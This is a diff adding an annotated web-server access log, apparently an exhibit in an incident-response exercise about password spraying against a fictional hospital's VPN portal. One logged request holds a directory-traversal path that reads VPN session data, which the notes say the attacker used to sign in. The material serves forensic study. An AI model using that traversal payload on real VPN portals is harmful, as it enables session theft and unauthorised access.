@@ -1,0 +1,13 @@
+# source: Apache combined access log — the VPN web portal, during the spraying
+# who ran it: Priya Raman pulls the portal's httpd access log
+# when: T+0122
+# host: rbh-vpn01 (10.72.5.10), portal vhost vpn.riverbend-health.test
+# note: the directory-traversal GET at 02:08 is the CVE-2026-31199 session-leak path on this VPN
+#   build; the attacker (python-requests UA from 192.0.2.77) read a session, then signed in at 02:14.
+#   203.0.113.60 (curl) checks the portal at 02:20 — a second actor host.
+
+192.0.2.77 - - [09/Nov/2026:01:29:58 +0000] "GET /remote/login?lang=en HTTP/1.1" 200 1884 "-" "Mozilla/5.0 (X11; Linux x86_64) python-requests/2.31"
+192.0.2.77 - - [09/Nov/2026:01:30:44 +0000] "POST /remote/logincheck HTTP/1.1" 403 71 "-" "python-requests/2.31"
+192.0.2.77 - - [09/Nov/2026:02:08:12 +0000] "GET /remote/fgt_lang?lang=/../../../..//////////dev/cmdb/sslvpn_websession HTTP/1.1" 200 5120 "-" "python-requests/2.31"
+192.0.2.77 - - [09/Nov/2026:02:14:36 +0000] "POST /remote/logincheck HTTP/1.1" 200 640 "-" "OpenVPN-connect/3.4.6"
+203.0.113.60 - - [09/Nov/2026:02:20:05 +0000] "GET /remote/login HTTP/1.1" 200 1884 "-" "curl/8.6.0"
